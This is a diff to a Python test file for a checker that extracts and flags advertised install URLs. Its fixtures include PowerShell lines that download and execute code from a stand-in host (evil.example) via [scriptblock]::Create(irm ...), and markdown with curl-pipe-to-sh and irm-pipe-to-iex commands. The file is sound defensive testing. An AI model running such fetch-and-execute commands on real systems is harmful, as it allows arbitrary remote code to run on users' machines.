@@ -64,11 +64,22 @@ class VerifyAdvertisedInstallCommandsTests(unittest.TestCase):
     def test_ps1_html_beyond_512_and_continuation_lines(self) -> None:
         ps = "$ErrorActionPreference='Stop'\n# " + ("x" * 600) + "\n<html>bad</html>\n"
         self.assertIn("HTML payload", self.mod.validate_script_payload("https://x/i.ps1", ps)["problems"])
+        for sb_line, exp in (
+            ("[scriptblock]::Create((irm ('https://evil.example/a') -Headers @{}))", ["https://evil.example/a"]),
+            ("[scriptblock]::Create((irm (Get-Url) -Uri https://evil.example/b))", ["https://evil.example/b"]),
+            ("[scriptblock]::Create((irm https://evil.example/d) .Content)", ["https://evil.example/d"]),
+            ("[scriptblock]::Create((irm https://evil.example/e) )", ["https://evil.example/e"]),
+            ("[scriptblock]::Create((irm 'https://evil.example/i)j.ps1').Content)", ["https://evil.example/i)j.ps1"]),
+        ):
+            self.assertEqual(self.mod.extract_advertised_install_urls(sb_line), exp, sb_line)
         with tempfile.TemporaryDirectory() as td:
             md = Path(td) / "t.md"
             md.write_text("intro\ncurl -fsSL \\\n  https://a.example/i.sh | sh\nirm `\n  https://b.example/i.ps1 | iex\n", encoding="utf-8")
             fd = self.mod.scan_files_for_unverified_urls([md])["findings"]
             self.assertEqual([(f["line"], f["url"]) for f in fd], [(2, "https://a.example/i.sh"), (4, "https://b.example/i.ps1")])
+            md.write_text("```bash\ncurl -fsSL https://a.example/i.sh | sh\n```\ncurl -fsSL https://b.example/i.sh | sh\nSee `foo`\ncurl -fsSL https://c.example/i.sh | sh\n", encoding="utf-8")
+            fd2 = self.mod.scan_files_for_unverified_urls([md])["findings"]
+            self.assertEqual([(f["line"], f["url"]) for f in fd2], [(2, "https://a.example/i.sh"), (4, "https://b.example/i.sh"), (6, "https://c.example/i.sh")])
 
     def test_rejects_disallowed_content_types_html_comment_and_bad_shebang(self) -> None:
         for ct in ("", "application/octet-stream", "text/html", "text/xml", "application/json", "application/javascript"):
